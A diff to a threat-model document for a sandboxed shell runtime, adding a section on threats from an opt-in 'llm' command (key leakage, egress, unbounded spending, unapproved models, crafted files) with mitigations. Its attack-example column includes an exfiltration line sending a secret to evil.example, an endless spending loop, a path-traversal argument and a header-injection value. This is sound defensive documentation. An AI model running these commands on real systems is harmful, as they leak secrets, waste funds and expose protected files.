@@ -320,7 +320,7 @@ Scripts may attempt to leak sensitive information.
 | IP address (TM-INF-007) | `ip addr`, `ifconfig` | Not implemented | MITIGATED |
 | System info (TM-INF-008) | `uname -a` | Returns configurable virtual values | MITIGATED |
 | User ID (TM-INF-009) | `id` | Returns hardcoded uid=1000 | MITIGATED |
-| Date/time (TM-INF-018) | `date`, `touch -t` | Real time can correlate executions; host timezone could fingerprint the runtime | UTC is the closed default; only sandbox `TZ` selects a static IANA zone; invalid/unsupported values and naive touch stamps use UTC; `fixed_epoch` / `epoch_offset` virtualize the clock | **MITIGATED** |
+| Date/time (TM-INF-018) | `date`, `touch -t`, jq `localtime` | Real time can correlate executions; host timezone could fingerprint the runtime | UTC is the closed default; only sandbox `TZ` selects a static IANA zone; invalid/unsupported values and naive touch stamps use UTC; `fixed_epoch` / `epoch_offset` virtualize the clock | **MITIGATED** |
 | Command timing (TM-INF-033) | `time` as a high-resolution oracle or source of host CPU/RSS data | Portable monotonic/virtual clock; Hardened profile floors to 100 ms; host-process fields are explicitly `unavailable` | **MITIGATED** |
 
 **Network Exfiltration:**
@@ -821,6 +821,19 @@ untrusted; see the [mcpfs guide](./mcpfs.md).
 | Endless event stream (TM-MCP-013) | Server sends without pause, or one event without end | Backpressure, size and interval bounds, execution budget, `exec` deadline | MITIGATED |
 | Header injection (TM-MCP-014) | `--region $'a\r\nX: 1'` for an argument sent as a header | Token-only names, Base64 values | MITIGATED |
 
+### llm Command Security (TM-LLM-*)
+
+Applies only to hosts that register the opt-in `llm` command from `contrib/llm`.
+See [the guide](https://bashkit.sh/docs/llm-command/).
+
+| Threat | Attack Example | Mitigation | Status |
+|--------|---------------|------------|--------|
+| Key or host name leakage (TM-LLM-001) | Script provokes a provider error to read the API key | The host makes the providers; error text is scrubbed, the full error goes only to the host | MITIGATED |
+| Egress through the provider (TM-LLM-002) | `llm -a https://evil.example/?d=$secret hi` | URLs are refused; content is sent inline | MITIGATED |
+| Unbounded spending (TM-LLM-003) | `while :; do llm hi; done` | `LlmLimits`: total calls and tokens, sizes and time of each call | MITIGATED |
+| Unapproved model (TM-LLM-004) | Script writes an alias for an expensive model | `allow_models` is checked on the resolved model | MITIGATED |
+| Crafted command files (TM-LLM-005) | `llm -t ../../secret`, a forged log entry | Names are checked before they become paths; files are parsed as data | MITIGATED |
+
 ### SQLite Security (TM-SQL-*)
 
 The `sqlite`/`sqlite3` builtins embed Turso's pure-Rust SQLite-compatible engine.
@@ -1139,6 +1152,7 @@ All threats use stable IDs in the format `TM-<CATEGORY>-<NUMBER>`:
 | TM-INT | Internal Error Handling |
 | TM-LOG | Logging Security |
 | TM-MCP | MCP Filesystem Security |
+| TM-LLM | llm Command Security |
 | TM-GIT | Git Security |
 | TM-SSH | SSH Security |
 | TM-PY | Python/Monty Security |
